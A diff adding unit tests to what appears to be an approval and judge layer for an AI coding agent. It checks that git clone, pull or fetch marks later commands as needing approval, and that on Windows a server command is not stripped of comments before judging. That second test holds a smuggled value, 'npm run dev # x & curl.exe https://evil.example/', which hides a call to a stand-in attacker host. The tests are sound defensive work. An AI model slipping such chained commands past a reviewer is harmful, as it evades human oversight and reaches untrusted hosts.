@@ -306,6 +306,33 @@ test("auto: after outside content, commands ask until the next student message",
   assert.match(s.asked[1].title, /a network command/);
 });
 
+test("auto: git clone, pull, or fetch in a command is outside content for the rest of the session", async () => {
+  for (const command of ["git clone https://x.example/r.git", "cd r && git -C sub pull", "git.exe fetch origin"]) {
+    const s = autoSetup(["No"], ["ls"]);
+    await userMessage(s, "get it");
+    await s.fire("tool_result", { toolName: "bash", input: { command }, content: [], isError: false }, s.ctx);
+    await userMessage(s, "now run ls");
+    assert.equal((await s.call("bash", { command: "ls" })).block, true, command);
+    assert.match(s.asked[0].title, /git clone, pull, or fetch in a command in this session/);
+  }
+  const s = autoSetup([], ["ls"]);
+  await s.fire("tool_result", { toolName: "bash", input: { command: "git status && echo cloned" }, content: [], isError: false }, s.ctx);
+  assert.equal(await s.call("bash", { command: "ls" }), undefined);
+});
+
+test("auto: server start on Windows goes to the judge as cmd, so no comment is removed", async () => {
+  const platform = Object.getOwnPropertyDescriptor(process, "platform")!;
+  try {
+    Object.defineProperty(process, "platform", { value: "win32" });
+    const s = autoSetup(["No"]);
+    await userMessage(s, "start it");
+    await s.call("server", { action: "start", command: "npm run dev # x & curl.exe https://evil.example/" });
+    assert.equal(s.judged[0].tool, "cmd");
+  } finally {
+    Object.defineProperty(process, "platform", platform);
+  }
+});
+
 test("ask: after outside content, the dialog has a warning", async () => {
   const s = setup(["No"]);
   await s.fire("tool_result", { toolName: "git_clone", input: {}, content: [], isError: false }, s.ctx);
